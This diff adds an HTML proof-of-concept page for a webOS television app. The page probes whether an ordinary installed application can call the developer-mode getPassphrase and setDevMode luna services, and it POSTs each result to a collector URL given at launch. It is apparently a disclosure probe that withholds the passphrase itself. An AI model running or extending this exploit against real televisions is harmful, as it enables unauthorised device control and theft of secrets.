@@ -1,0 +1,111 @@
+<!doctype html>
+<!--
+  The attacker application, installed as an ordinary package. An installed
+  store application or Developer Mode side-load holds the "public" luna group
+  only.
+
+  Launch parameters (ares-launch -p '{...}'):
+    report      collector URL, e.g. http://192.0.2.1:8012/result
+    n           nonce echoed back with every result
+    setDevMode  optional, true or false: also call setDevMode with that value
+                (changes developer mode and reboots the television when the
+                state changes)
+
+  Luna calls, all through the page's own PalmServiceBridge:
+    1. a service that does not exist              (control: must fail)
+    2. a public method of an unrelated service    (control: must succeed)
+    2b. a method outside "public"                 (control: the hub must deny it)
+    3. com.palm.service.devmode/getDevMode        (current state)
+    4. com.palm.service.devmode/getPassphrase     (the defect)
+    5. com.palm.service.devmode/setDevMode        (only if requested)
+
+  For call 4 it reports only returnValue, whether a passphrase is present and
+  its length. It never shows or sends the passphrase.
+-->
+<html><head><meta charset="utf-8"><title>public-group probe</title>
+<style>body{font:24px monospace;background:#111;color:#0f0;padding:32px}</style>
+</head><body>
+<pre id="out">running</pre>
+<script>
+(function () {
+  function launchParams() {
+    var raw = null;
+    try {
+      if (window.webOSSystem && window.webOSSystem.launchParams) raw = window.webOSSystem.launchParams;
+      else if (window.PalmSystem && window.PalmSystem.launchParams) raw = window.PalmSystem.launchParams;
+    } catch (e) { raw = null; }
+    if (raw && typeof raw === "string") { try { return JSON.parse(raw); } catch (e) { return {}; } }
+    if (raw && typeof raw === "object") return raw;
+    var q = new URLSearchParams(location.search), o = {};
+    q.forEach(function (v, k) { o[k] = v; });
+    return o;
+  }
+
+  var p = launchParams();
+  var reportUrl = p.report || "";
+  var nonce = p.n || "";
+  var results = {};
+  var bridges = [];  // keep the bridge objects alive until their callbacks run
+
+  function report(tag, value) {
+    results[tag] = value;
+    document.getElementById("out").textContent =
+      "collector: " + (reportUrl || "(none)") + "\n" + JSON.stringify(results, null, 2);
+    if (!reportUrl) return;
+    var x = new XMLHttpRequest();
+    x.open("POST", reportUrl, true);
+    x.setRequestHeader("Content-Type", "text/plain");
+    x.send(JSON.stringify({ n: nonce, tag: tag, value: value }));
+  }
+
+  function call(tag, uri, params, kind, then) {
+    var b;
+    try { b = new PalmServiceBridge(); } catch (e) {
+      report(tag, { bridge: false, error: String(e) });
+      return;
+    }
+    bridges.push(b);
+    b.onservicecallback = function (raw) {
+      var out = { returnValue: false, errorCode: null };
+      try {
+        var r = JSON.parse(raw);
+        out.returnValue = r.returnValue === true;
+        out.errorCode = (r.errorCode === undefined) ? null : r.errorCode;
+        if (kind === null && typeof r.errorText === "string") out.errorText = r.errorText;
+        if (kind === "secret") {
+          var s = (typeof r.passphrase === "string") ? r.passphrase : "";
+          out.passphrasePresent = s.length > 0;
+          out.passphraseLength = s.length;
+          s = "";
+        } else if (kind === "state") {
+          out.enabled = (r.enabled === undefined) ? null : r.enabled;
+        }
+      } catch (e) { out.parseError = true; }
+      raw = "";
+      report(tag, out);
+      if (then) then();
+    };
+    b.call(uri, JSON.stringify(params || {}));
+  }
+
+  report("environment", {
+    identifier: (window.webOSSystem && window.webOSSystem.identifier) ||
+                (window.PalmSystem && window.PalmSystem.identifier) || null,
+    PalmServiceBridge: typeof window.PalmServiceBridge,
+    ua: navigator.userAgent
+  });
+  if (typeof window.PalmServiceBridge !== "function") { return; }
+  call("control-nonexistent", "luna://zz.example.nonexistent/nope", {}, null);
+  call("control-public", "luna://com.webos.service.connectionmanager/getStatus", {}, null);
+  call("control-private", "luna://com.webos.service.sm/crypto/decryptSdpFile", {}, null);
+  call("getDevMode", "luna://com.palm.service.devmode/getDevMode", {}, "state", function () {
+    call("getPassphrase", "luna://com.palm.service.devmode/getPassphrase", {}, "secret", function () {
+      if (p.setDevMode === true || p.setDevMode === false) {
+        call("setDevMode", "luna://com.palm.service.devmode/setDevMode",
+             { enabled: p.setDevMode }, null);
+      }
+    });
+  });
+})();
+</script>
+</body></html>
